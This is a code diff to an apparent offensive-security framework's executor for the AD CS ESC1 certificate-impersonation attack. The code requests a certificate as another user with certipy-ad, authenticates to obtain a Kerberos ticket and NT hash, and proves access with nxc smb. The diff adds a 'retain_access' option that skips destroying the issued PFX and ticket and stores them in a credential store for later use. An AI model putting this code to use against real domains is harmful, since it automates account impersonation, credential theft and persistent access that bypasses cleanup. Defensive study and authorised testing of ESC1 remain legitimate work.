@@ -66,10 +66,12 @@ from typing import Any, Optional
 
 from ..recommend import ParamSpec, ParamValue, values
 from .. import proof
+from .. import states
+from ..credential_store import CredentialStore
 from ._reveal_common import pkinit_hashes
 from ._rollback_common import key_material_obligation, key_material_paths
-from .base import (SecretReveal, ValidationExecutor, ExecutorContext, StepRecord, RunResult,
-                   redact_argv)
+from .base import (CAP_CCACHE, CAP_PFX, Credential, SecretReveal, ValidationExecutor,
+                   ExecutorContext, StepRecord, RunResult, redact_argv)
 
 
 # ---- certipy / nxc output markers (UNVERIFIED -- see module docstring) --------
@@ -100,6 +102,7 @@ class ADCSESC1Executor(ValidationExecutor):
     technique_class = "adcs"
     terminal_kind = "cert_issued_and_used"
     mutating = True
+    retention_supported = True
     verified_recipe = True
     recipe_ref = ("#66146 C1 ADCS-ESC1 = certipy-ad req -template <ESC1> -upn "
                   "<impersonate>@<dom> -ca <CA> -target <cahost> [-ldap-scheme ldap] "
@@ -186,8 +189,10 @@ class ADCSESC1Executor(ValidationExecutor):
             "(issue cert -> pfx + serial)",
             f"certipy-ad auth -pfx *** -dc-ip {dc}   (PKINIT -> TGT + NT hash)",
             f"nxc smb {v['target_host']} --use-kcache   (ticket-backed access = proof)",
-            "ROLLBACK: destroy issued key material (<impersonate>.pfx + .ccache) "
-            "-- certipy has no revoke; CA-DB Certificate Hold is an N3 follow-up",
+            ("RETAIN: save proved PFX and ticket in the private credential store"
+             if ctx.config.retain_access else
+             "ROLLBACK: destroy issued key material (<impersonate>.pfx + .ccache) "
+             "-- certipy has no revoke; CA-DB Certificate Hold is an N3 follow-up"),
         ]
 
     # ---------------------------------------------------------------- auth argv
@@ -208,6 +213,38 @@ class ADCSESC1Executor(ValidationExecutor):
     # ---------------------------------------------------------------- execute
     def revealed_secrets(self, artifact: dict) -> list[SecretReveal]:
         return list(artifact.get("_reveal", []))
+
+    def produced(self, ctx, finding, params, artifact):
+        recovered = super().produced(ctx, finding, params, artifact)
+        if artifact.get("complete"):
+            recovered.extend(artifact.get("_retained_credentials", ()))
+        return recovered
+
+    def _retained_credentials(self, ctx, principal, pfx, ccache):
+        """Persist both proved bearer forms before marking access retained."""
+        if not pfx or not ccache:
+            raise ValueError("missing bearer material")
+        for path in (pfx, ccache):
+            material = Path(path)
+            if not material.is_file() or not material.stat().st_size:
+                raise ValueError("missing bearer material")
+            material.chmod(0o600)
+        if "\\" in principal:
+            realm, name = principal.rsplit("\\", 1)
+            account = f"{name}@{realm}"
+        else:
+            account = (principal if "@" in principal else
+                       f"{principal}@{ctx.config.domain}")
+        credentials = [
+            Credential(state=states.cred_for(account), channel=channel,
+                       value=str(path), principal=account, domain=ctx.config.domain,
+                       secret_type=kind, source_technique=self.technique,
+                       auth_usable=(kind == "ccache"))
+            for kind, channel, path in (("pfx", CAP_PFX, pfx),
+                                        ("ccache", CAP_CCACHE, ccache))
+        ]
+        CredentialStore.from_config(ctx.config).upsert(credentials)
+        return credentials
 
     def execute(self, ctx: ExecutorContext, finding, params: dict[str, ParamValue]) -> dict:
         # Private recovery channel, populated before downstream proof/cleanup.
@@ -237,6 +274,10 @@ class ADCSESC1Executor(ValidationExecutor):
         mutation = {"applied": False,
                     "rollback": {"performed": False, "method": None, "verified": False}}
 
+        if cfg.retain_access and ctx.composed:
+            errors.append("retention_unsupported_in_composed_chain")
+            return finish_artifact(steps, gate, mutation, None, False, errors)
+
         def record(name, argv, res, ok, note=""):
             steps.append(StepRecord(name=name, ok=ok, argv_display=redact_argv(argv),
                                     returncode=res.returncode, note=note))
@@ -261,7 +302,8 @@ class ADCSESC1Executor(ValidationExecutor):
         ctx._pending_teardown = key_material_obligation(out_dir, ca=ca, serial=None)
         res = ctx.runner.run(req_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         req_out = (res.stdout or "") + (res.stderr or "")
-        issued_ok = bool(_RE_REQ_ISSUED.search(req_out))
+        issued_ok = bool(res.returncode == 0 and not res.error and not res.timed_out
+                         and _RE_REQ_ISSUED.search(req_out))
         serial = self._parse_serial(req_out)                 # for rollback (public)
         pfx = self._parse_pfx(req_out, out_dir, impersonate)  # secret (masked/dropped)
         ctx._pending_teardown.update(serial=serial, pfx=pfx)
@@ -277,7 +319,8 @@ class ADCSESC1Executor(ValidationExecutor):
         res = ctx.runner.run(auth_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         auth_out = (res.stdout or "") + (res.stderr or "")
         artifact["_reveal"].extend(pkinit_hashes(self.technique, impersonate, auth_out))
-        auth_ok = bool(_RE_AUTH_OK.search(auth_out))
+        auth_ok = bool(res.returncode == 0 and not res.error and not res.timed_out
+                       and _RE_AUTH_OK.search(auth_out))
         ccache = self._parse_ccache(auth_out, out_dir)        # secret path (masked/dropped)
         ctx._pending_teardown["ccache"] = ccache
         record("cert_auth", auth_argv, res, auth_ok,
@@ -294,7 +337,9 @@ class ADCSESC1Executor(ValidationExecutor):
                                  env={"KRB5CCNAME": ccache} if ccache else None,
                                  cwd=str(out_dir))
             nxc_out = res.stdout or ""
-            nxc_ok = bool(_RE_NXC_PWNED.search(nxc_out) or _RE_NXC_AUTH_OK.search(nxc_out))
+            nxc_ok = bool(res.returncode == 0 and not res.error and not res.timed_out
+                          and (_RE_NXC_PWNED.search(nxc_out) or
+                               _RE_NXC_AUTH_OK.search(nxc_out)))
             record("nxc_access", nxc_argv, res, nxc_ok,
                    note="pwn3d" if _RE_NXC_PWNED.search(nxc_out) else "auth" if nxc_ok
                    else "access failed")
@@ -317,7 +362,18 @@ class ADCSESC1Executor(ValidationExecutor):
             extra={"ca": ca, "template": template, "ca_host": ca_host},
         )
 
-        # 4) rollback (ALWAYS, since we issued a cert): destroy the key material.
+        # 4) Keep only proved, privately stored material. Failed persistence
+        # or proof still takes the ordinary verified cleanup path.
+        if cfg.retain_access and cert_used_ok:
+            try:
+                artifact["_retained_credentials"] = self._retained_credentials(
+                    ctx, impersonate, pfx, ccache)
+            except (OSError, ValueError, TypeError):
+                errors.append("retention_persistence_failed")
+            else:
+                mutation["retained"] = True
+                return finish_artifact(steps, gate, mutation, terminal_fact, True, errors)
+
         self._rollback(ctx, ca, serial, mutation, steps, errors, pfx, ccache)
         if mutation["applied"]:
             # The recovered NT hash/TGT is unrollbackable -> advise rotation
@@ -326,7 +382,8 @@ class ADCSESC1Executor(ValidationExecutor):
             if serial:
                 errors.append(f"advisory:ca_db_revocation_followup:serial={serial}")
 
-        complete = bool(cert_used_ok and mutation["rollback"]["verified"])
+        complete = bool(cert_used_ok and mutation["rollback"]["verified"]
+                        and not cfg.retain_access)
         return finish_artifact(steps, gate, mutation, terminal_fact, complete, errors)
 
     def teardown(self, ctx, obligation) -> dict:
